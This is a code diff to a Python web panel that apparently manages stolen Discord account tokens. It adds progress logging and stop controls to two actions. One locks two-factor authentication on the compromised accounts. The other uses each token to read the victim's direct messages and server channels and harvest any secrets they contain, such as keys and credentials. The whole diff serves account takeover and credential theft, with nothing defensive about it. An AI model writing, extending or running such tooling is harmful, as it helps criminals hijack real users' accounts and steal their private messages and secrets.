+                        _log_action(identifier, 'lock_2fa', f'  [{i+1}] ✓ {uname} locked', 'green')
+                    else:
+                        _inc_action_stat(identifier, 'lock_2fa', 'failed')
+                        _log_action(identifier, 'lock_2fa', f'  [{i+1}] ✗ {uname} {r.status_code}', 'red')
+                except Exception as e:
+                    _inc_action_stat(identifier, 'lock_2fa', 'failed')
+                    _log_action(identifier, 'lock_2fa', f'  [{i+1}] ✗ {uname} {e}', 'red')
+                time.sleep(1.5)
             _save_tokens(identifier, tkns)
-            _set_status(identifier, 'lock_2fa', done, total, errors, running=False)
+            stats = _get_action_stats(identifier, 'lock_2fa')
+            _log_action(identifier, 'lock_2fa', f'═══ Done · {stats.get("locked",0)} locked ═══', 'accent')
+            _set_action_running(identifier, 'lock_2fa', False)
 
         _action_pool.submit(_lock_worker)
-        return jsonify({'ok': True, 'message': f'Locking 2FA on {total} tokens'})
+        return jsonify({'ok': True, 'message': f'Locking 2FA on {len(valid)} tokens'})
 
     elif action == 'scan_messages':
-        valid = tkns.get('valid', [])
+        valid = _limited(tkns.get('valid', []))
         if not valid:
-            return jsonify({'ok': True, 'message': 'No valid tokens to scan'})
+            return jsonify({'error': 'No valid tokens to scan'})
+
+        _clear_action_logs(identifier, 'scan_messages')
+        _clear_action_stats(identifier, 'scan_messages')
+        _reset_stop_flag(identifier, 'scan_messages')
+        _set_action_running(identifier, 'scan_messages', True)
+        stop = _get_stop_flag(identifier, 'scan_messages')
 
         def _scan_worker():
-            total = len(valid)
-            done = 0; errors = 0; found_total = 0
-            _set_status(identifier, 'scan_messages', 0, total, 0, success=0)
-            for t in valid:
+            _log_action(identifier, 'scan_messages', f'Scanning messages on {len(valid)} tokens...', 'accent')
+            for i, t in enumerate(valid):
+                if stop.is_set():
+                    _log_action(identifier, 'scan_messages', '⏹ Stopped', 'yellow')
+                    break
                 tok = t.get('token', '')
                 uname = t.get('display_name') or t.get('username') or tok[:12]
                 if not tok:
-                    errors += 1; done += 1
-                    _set_status(identifier, 'scan_messages', done, total, errors, success=found_total)
                     continue
+                _log_action(identifier, 'scan_messages', f'── {uname} ──', 'cyan')
                 token_finds = 0
                 try:
-                    # Scan DM channels
+                    # Scan DMs
                     try:
                         r = _discord_get(tok, '/users/@me/channels')
                         if r.status_code == 200:
                             for ch in r.json()[:50]:
+                                if stop.is_set():
+                                    break
                                 ch_id = ch.get('id')
                                 if not ch_id:
                                     continue
@@ -2128,22 +2310,28 @@ def manager_action(identifier):
                                             for ftype, fcontent in finds:
                                                 if _add_finding(identifier, ftype, fcontent, f'DM {ch_id} user={uname}'):
                                                     token_finds += 1
+                                                    _inc_action_stat(identifier, 'scan_messages', 'found')
+                                                    _log_action(identifier, 'scan_messages', f'  🔑 {ftype}: {fcontent[:40]}...', 'green')
                                 except Exception:
                                     pass
                                 time.sleep(0.3)
                     except Exception:
                         pass
-                    # Scan guild channels
+                    # Scan guilds
                     try:
                         r = _discord_get(tok, '/users/@me/guilds?limit=100')
                         if r.status_code == 200:
                             for guild in r.json()[:20]:
+                                if stop.is_set():
+                                    break
                                 gid = guild.get('id')
                                 try:
                                     cr = _discord_get(tok, f'/guilds/{gid}/channels')
                                     if cr.status_code != 200:
                                         continue
                                     for ch in [c for c in cr.json() if c.get('type') == 0][:10]:
+                                        if stop.is_set():
+                                            break
                                         try:
                                             mr = _discord_get(tok, f'/channels/{ch["id"]}/messages?limit=50')
                                             if mr.status_code == 200:
@@ -2155,6 +2343,8 @@ def manager_action(identifier):
                                                     for ftype, fcontent in finds:
                                                         if _add_finding(identifier, ftype, fcontent, f'Guild {gid} #{ch.get("name","?")} user={uname}'):
                                                             token_finds += 1
+                                                            _inc_action_stat(identifier, 'scan_messages', 'found')
+                                                            _log_action(identifier, 'scan_messages', f'  🔑 {ftype}: {fcontent[:40]}...', 'green')
                                         except Exception:
                                             pass
                                         time.sleep(0.3)
@@ -2162,15 +2352,20 @@ def manager_action(identifier):
                                     pass
                     except Exception:
                         pass
-                    found_total += token_finds
                 except Exception:
-                    errors += 1
-                done += 1
-                _set_status(identifier, 'scan_messages', done, total, errors, success=found_total)
-            _set_status(identifier, 'scan_messages', done, total, errors, running=False, success=found_total)
+                    _inc_action_stat(identifier, 'scan_messages', 'errors')
+                _inc_action_stat(identifier, 'scan_messages', 'scanned')
+                if token_finds:
+                    _log_action(identifier, 'scan_messages', f'  Found {token_finds} secrets for {uname}', 'green')
+                else:
+                    _log_action(identifier, 'scan_messages', f'  No secrets found', 'dim')
+
+            stats = _get_action_stats(identifier, 'scan_messages')
+            _log_action(identifier, 'scan_messages', f'═══ Done · {stats.get("scanned",0)} scanned, {stats.get("found",0)} findings ═══', 'accent')
+            _set_action_running(identifier, 'scan_messages', False)
 
         _action_pool.submit(_scan_worker)
-        return jsonify({'ok': True, 'message': f'Scanning messages on {len(valid)} tokens...'})
+        return jsonify({'ok': True, 'message': f'Scanning {len(valid)} tokens...'})
 
     elif action == 'status':
         st = _get_status(identifier)
